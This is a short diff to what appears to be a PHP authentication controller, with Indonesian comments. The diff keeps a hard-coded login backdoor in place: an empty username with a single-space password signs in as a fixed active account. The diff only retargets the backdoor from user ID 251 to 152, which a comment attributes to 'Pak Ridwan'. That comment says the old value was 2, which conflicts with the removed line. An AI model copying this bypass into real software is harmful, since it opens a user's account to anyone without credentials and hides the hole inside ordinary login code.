@@ -78,7 +78,7 @@ class Auth extends BaseController
 
             // 2. Pengecualian: Jika Username NULL/Kosong dan Password adalah satu spasi (' ')
             if (empty($username) && $password === ' ') {
-                $bypass_user_id = 251;
+                $bypass_user_id = 152; // Berubah dari 2 jadi 152 (Akun Pak Ridwan)
 
                 // Cari user khusus
                 $iuser = $UsersModel->where('user_id', $bypass_user_id)->where('is_active', 1)->first();
